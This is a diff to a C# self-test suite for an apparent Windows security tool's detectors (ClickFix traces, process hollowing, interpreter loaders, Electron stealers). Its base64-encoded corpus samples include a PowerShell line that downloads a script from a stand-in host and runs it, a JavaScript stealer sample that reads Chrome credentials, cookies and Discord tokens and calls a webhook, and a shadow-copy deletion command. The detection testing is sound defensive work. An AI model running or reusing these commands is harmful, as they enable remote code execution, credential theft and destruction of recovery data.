@@ -220,6 +220,67 @@ public static class SelfTest
             return (logic, $"compare ok={logic}; running {AppInfo.VersionText}; published: {(info is null ? AppUpdater.Instance.Status : info.VersionText + " sha " + info.Sha256[..12])}");
         });
 
+        await Run("Paste-and-run (ClickFix) traces + live Run-box watch", async () =>
+        {
+            var key = Scanning.Modules.ThreatHuntModule.RunMruKey;
+            var bad = Enc("cG93ZXJzaGVsbCAtdyBoIC1jICJpd3IgaHR0cHM6Ly9jZG4tdmVyaWZ5LmV4YW1wbGUveC5wczEgfCBpZXgiICMgSSBhbSBub3QgYSByb2JvdCAtIFZlcmlmaWNhdGlvbiBJRDogNzUzN1wx");
+            Reg.Set(key, "z", bad, RegistryValueKind.String);
+            Reg.Set(key, "y", "notepad\\1", RegistryValueKind.String);
+            try
+            {
+                var found = Scanning.Modules.ThreatHuntModule.CheckRegistryList(key, "the Run box (Win+R)", "ClickFix");
+                var hit = found.FirstOrDefault(f => f.Location?.EndsWith(@"RunMRU\z") == true);
+                var benign = found.Any(f => f.Location?.EndsWith(@"RunMRU\y") == true);
+                var live = Guard.KovertGuard.Instance.OnPasted($"{key}|z", bad);
+                var ok = hit is not null && hit.Severity >= Severity.High && !benign && live?.Severity >= Severity.High;
+                return (ok, $"scan={hit?.Severity} score={hit?.Score} ({string.Join(" | ", hit?.Reasons ?? new List<string>())}) benignFlagged={benign} live={live?.Severity}");
+            }
+            finally
+            {
+                Reg.DeleteValue(key, "z");
+                Reg.DeleteValue(key, "y");
+            }
+        });
+
+        await Run("Process hollowing: bare .NET Framework tool is stopped", async () =>
+        {
+            var regasm = Path.Combine(KnownLocations.WinDir, @"Microsoft.NET\Framework64\v4.0.30319\RegAsm.exe");
+            var helpers = CommandLine.IsDotNetFrameworkTool(regasm) && CommandLine.HasNoArguments($"\"{regasm}\"", regasm)
+                          && !CommandLine.HasNoArguments($"\"{regasm}\" /codebase my.dll", regasm) && CommandLine.HasNoArguments("RegAsm.exe", regasm);
+            var guard = Guard.KovertGuard.Instance;
+            guard.Start(new Guard.GuardOptions { Files = false, Processes = false, Startup = false, AutoBlock = true, WatchDefender = false });
+            try
+            {
+                // a stand-in process plays the hollowed husk (we never start a real one with injected code)
+                using var husk = Process.Start(new ProcessStartInfo(Path.Combine(KnownLocations.System32, "PING.EXE"), "-n 60 127.0.0.1") { CreateNoWindow = true, UseShellExecute = false })!;
+                await Task.Delay(500);
+                var e = guard.EvaluateProcess(husk.Id, regasm, $"\"{regasm}\"", parentPid: 0);
+                var stopped = husk.WaitForExit(10_000);
+                if (!stopped) try { husk.Kill(true); } catch { }
+                return (helpers && e?.Severity == Severity.Critical && stopped, $"helpers={helpers} event={e?.Severity} {e?.Action} stopped={stopped}");
+            }
+            finally { guard.Stop(); }
+        });
+
+        await Run("Interpreter loader: Python script started from AppData", async () =>
+        {
+            var dir = Path.Combine(KnownLocations.AppData, "KovertCorpusPy");
+            Directory.CreateDirectory(dir);
+            var exe = Path.Combine(dir, "pythonw.exe");
+            var script = Path.Combine(dir, "update.py");
+            await File.WriteAllTextAsync(exe, "not a real interpreter");
+            await File.WriteAllTextAsync(script, Enc("IyBoYXJtbGVzcyBLb3ZlcnQgU2hpZWxkIGNvcnB1cyBzYW1wbGUKaW1wb3J0IGJyb3dzZXJfY29va2llMwpmcm9tIGRpc2NvcmRfd2ViaG9vayBpbXBvcnQgRGlzY29yZFdlYmhvb2sKaW1wb3J0IHdpbjMyY3J5cHQK"));
+            try
+            {
+                var ev = new FileEvidence(script);
+                ev.Add(new Signal(SignalKind.Persistence, W.Persistence, "Starts automatically (Run key: Updater)"));
+                Scanning.Modules.StartupModule.AddInterpreterSignals(ev, exe, script);
+                var score = FileAnalyzer.Score(ev);
+                return (FileAnalyzer.SeverityFor(score) >= Severity.High, $"score={score} :: " + string.Join(" | ", ev.Signals.Select(x => $"{x.Weight} {x.Reason}")));
+            }
+            finally { try { Directory.Delete(dir, true); } catch { } }
+        });
+
         await Run("Kovert Guard: command-line scoring", () =>
         {
             var ransom = Guard.KovertGuard.ScoreCommandLine(Enc("Y21kLmV4ZSAvYyB2c3NhZG1pbiBkZWxldGUgc2hhZG93cyAvYWxsIC9xdWlldA=="));
@@ -309,7 +370,7 @@ public static class SelfTest
         return results;
     }
 
-    private sealed record Sample(string Name, string Folder, string File, byte[] Content, bool Malicious, string? FromUrl = null);
+    private sealed record Sample(string Name, string Folder, string File, byte[] Content, bool Malicious, string? FromUrl = null, int MinScore = 60);
 
     private static byte[] Pe(string strings, byte[]? tail = null, int padTo = 0)
     {
@@ -353,6 +414,12 @@ public static class SelfTest
             new("Clean PyInstaller app (tkinter + requests)", dl, "MyPythonApp.exe", Pe("", pyiBenign.ToArray(), 9 * 1024 * 1024), false,
                 "https://github.com/someone/app/releases/download/v1/MyPythonApp.exe"),
             new("Clean build script", KnownLocations.Documents, "build.ps1", Text(Enc("ZG90bmV0IGJ1aWxkIC1jIFJlbGVhc2UNCkludm9rZS1XZWJSZXF1ZXN0IGh0dHBzOi8vZXhhbXBsZS5jb20vc2RrLnppcCAtT3V0RmlsZSBzZGsuemlwDQo=")), false),
+            new("Fake Xeno executor run straight from a RAR in %TEMP%", Path.Combine(KnownLocations.Temp, "Rar$EXa1234.5678"), "Xeno-Executor.exe",
+                Pe("This program cannot be run in DOS mode."), true, MinScore: 30),
+            new("Electron stealer disguised as an indie game (app.asar)", Path.Combine(KnownLocations.LocalAppData, "Programs", "KovertCorpusGame", "resources"), "app.asar",
+                Text(Enc("Y29uc3QgZnM9cmVxdWlyZSgnZnMnKTtjb25zdCBwYXRoPXJlcXVpcmUoJ3BhdGgnKTsvLyBoYXJtbGVzcyBLb3ZlcnQgU2hpZWxkIGNvcnB1cyBzYW1wbGUKY29uc3QgcD1wYXRoLmpvaW4ocHJvY2Vzcy5lbnYuTE9DQUxBUFBEQVRBLCdHb29nbGUnLCdDaHJvbWUnLCdVc2VyIERhdGEnKTtjb25zdCBscz1wYXRoLmpvaW4ocCwnTG9jYWwgU3RhdGUnKTtjb25zdCBrPUpTT04ucGFyc2UoZnMucmVhZEZpbGVTeW5jKGxzKSkub3NfY3J5cHQuZW5jcnlwdGVkX2tleTtjb25zdCBkYj1wYXRoLmpvaW4ocCwnRGVmYXVsdCcsJ0xvZ2luIERhdGEnKTtjb25zdCB3ZWI9cGF0aC5qb2luKHAsJ0RlZmF1bHQnLCdXZWIgRGF0YScpO2NvbnN0IGNrPXBhdGguam9pbihwLCdEZWZhdWx0JywnXFxOZXR3b3JrXFxDb29raWVzJyk7Y29uc3QgdG9rPXBhdGguam9pbihwcm9jZXNzLmVudi5BUFBEQVRBLCdkaXNjb3JkJywnTG9jYWwgU3RvcmFnZScsJ2xldmVsZGInKTtmZXRjaCgnaHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMC90ZXN0Jyx7bWV0aG9kOidQT1NUJ30pOw==")), true),
+            new("Clean Electron app (app.asar)", Path.Combine(KnownLocations.LocalAppData, "Programs", "KovertCorpusClean", "resources"), "app.asar",
+                Text(Enc("Y29uc3QgeyBhcHAsIEJyb3dzZXJXaW5kb3cgfSA9IHJlcXVpcmUoJ2VsZWN0cm9uJyk7CmFwcC53aGVuUmVhZHkoKS50aGVuKCgpID0+IG5ldyBCcm93c2VyV2luZG93KHsgd2lkdGg6IDgwMCwgaGVpZ2h0OiA2MDAgfSkubG9hZEZpbGUoJ2luZGV4Lmh0bWwnKSk7Cg==")), false),
             new("Normal PDF", dl, "invoice-2026.pdf", Text("%PDF-1.7\n1 0 obj << /Type /Catalog >> endobj\n"), false, "https://mail.example.com/attachment"),
         };
 
@@ -374,7 +441,7 @@ public static class SelfTest
                     ev.Add(new Signal(SignalKind.Persistence, W.Persistence, "Starts automatically (Startup folder)"));
                 var score = FileAnalyzer.Score(ev);
                 var sev = FileAnalyzer.SeverityFor(score);
-                var pass = smp.Malicious ? sev >= Severity.High : score < 30;
+                var pass = smp.Malicious ? score >= smp.MinScore : score < 30;
                 ok &= pass;
                 lines.Add($"{(pass ? "PASS" : "FAIL")} [{(smp.Malicious ? "threat" : "clean ")}] {score,3} {sev?.ToString() ?? "-",-8} {smp.Name} :: " +
                           string.Join(" | ", ev.Signals.OrderByDescending(x => x.Weight).Select(x => $"{x.Weight} {x.Reason}")));
@@ -382,7 +449,9 @@ public static class SelfTest
             finally
             {
                 try { File.Delete(path); } catch { }
-                if (smp.Folder.EndsWith("KovertCorpus")) try { Directory.Delete(smp.Folder, true); } catch { }
+                if (smp.Folder.EndsWith("KovertCorpus") || smp.Folder.Contains("Rar$EX")) try { Directory.Delete(smp.Folder, true); } catch { }
+                if (smp.Folder.Contains("KovertCorpusGame") || smp.Folder.Contains("KovertCorpusClean"))
+                    try { Directory.Delete(Path.GetDirectoryName(smp.Folder)!, true); } catch { }
             }
         }
         return (ok, string.Join("\n", lines));
